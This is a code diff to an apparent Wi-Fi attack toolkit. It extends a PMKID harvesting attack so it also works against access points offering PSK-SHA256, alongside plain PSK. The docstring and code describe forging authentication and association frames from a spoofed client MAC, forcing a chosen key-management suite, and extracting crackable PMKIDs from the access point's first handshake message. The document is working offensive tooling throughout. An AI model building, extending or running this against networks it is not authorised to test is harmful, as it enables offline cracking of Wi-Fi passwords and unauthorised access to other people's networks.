@@ -3,9 +3,9 @@
 Sequence per attempt:
     1. Inject Auth Req (Open System, seq=1) from a forged client MAC.
     2. Listen briefly for Auth Resp (status=0 means the AP will engage).
-    3. Inject Assoc Req carrying a forced-PSK RSN IE (the AP's ciphers, AKM=PSK)
-       + SSID + rates, a client selects one AKM, and PSK is what yields a
-       harvestable PMKID; we bail first if the AP offers no PSK AKM.
+    3. Inject Assoc Req carrying a forced-PSK RSN IE (the AP's ciphers, AKM=PSK
+       or PSK-SHA256) + SSID + rates, a client selects one AKM, and those yield
+       a harvestable PMKID; we bail first if the AP offers neither.
     4. Wait for the AP's EAPOL M1. Many WPA2-PSK APs ship a PMKID KDE in
        the Key Data. The existing frame parser surfaces it as
        ``parsed['eapol_pmkid']`` and the WlanInterface populates
@@ -34,7 +34,7 @@ from wifit3.models import AccessPoint
 from wifit3.dot11 import build_deauth, mac_to_str, str_to_mac
 from wifit3.dot11.ie import force_psk_akm, GENERIC_RSN_IE
 from wifit3.dot11.pmf import PmfPosture
-from wifit3.dot11.rsn import AKM_PSK
+from wifit3.dot11.rsn import AKM_PSK, AKM_PSK_SHA256
 
 from . import treelog
 from .campaign import Campaign
@@ -53,9 +53,8 @@ class PmkidFail(enum.Enum):
     NO_RESPONSE = "no_response"     # never got an M1 (AP stayed silent)
 
 
-# Only plain PSK: the active harvester forces AKM=PSK and stops at M1, so it yields the HMAC-SHA1
-# PMKID alone. (FT-PSK/PSK-SHA256 PMKIDs also crack but need an M2; see crack.handshake.crackable_pmkid_akm.)
-_HARVESTABLE_AKMS = (AKM_PSK,)
+# In order of preference. FT-PSK is left out: its PMKID needs an M2 to crack (crack.handshake.crackable_pmkid_akm).
+_HARVESTABLE_AKMS = (AKM_PSK, AKM_PSK_SHA256)
 
 
 class PmkidHarvestAttack(Campaign):
@@ -113,7 +112,7 @@ class PmkidHarvestAttack(Campaign):
         self.m1_timeout = m1_timeout
         self.fail_reason: Optional[PmkidFail] = None
         self.pmkid: Optional[bytes] = None
-        # The Assoc RSN IE (single AKM=PSK), rebuilt from the AP's ciphers.
+        # The Assoc RSN IE (single AKM), rebuilt from the AP's ciphers.
         self._assoc_rsn_ie: bytes = GENERIC_RSN_IE
 
     @property
@@ -152,7 +151,7 @@ class PmkidHarvestAttack(Campaign):
             logger.info("[PMKID] %s has invalid PMF, skipping.", self.ap.bssid)
             return
 
-        # Force a single AKM = PSK in our Assoc IE
+        # A client claims a single AKM in its Assoc IE
         akm = next((a for a in _HARVESTABLE_AKMS
                     if a in (self.ap.akm_suites or ())), None)
         if akm is None:
@@ -165,7 +164,7 @@ class PmkidHarvestAttack(Campaign):
         self._assoc_rsn_ie = (
             force_psk_akm(base_rsn, akm, pmf_capable=self.ap.pmf_capable) or GENERIC_RSN_IE
         )
-        logger.info("[PMKID] forged Assoc RSN IE (AKM→PSK 0x%02x, mfp_capable=%s): %s",
+        logger.info("[PMKID] forged Assoc RSN IE (AKM 0x%02x, mfp_capable=%s): %s",
                     akm, self.ap.pmf_capable, self._assoc_rsn_ie.hex())
 
         lease = self.array.lease(channel=self.ap.channel, bssid=self.bssid_bytes)
@@ -204,7 +203,7 @@ class PmkidHarvestAttack(Campaign):
                         await asyncio.sleep(0.5)
                         if hs.pmkid:
                             if hs.pmkid_akm is None:
-                                hs.pmkid_akm = AKM_PSK    # we negotiated PSK in our Assoc
+                                hs.pmkid_akm = akm    # the one we claimed in our Assoc
                             logger.info(
                                 f"[PMKID] Harvested {hs.pmkid.hex()} from {self.ap.bssid} "
                                 f"(STA {mac_to_str(self.source_mac)})"
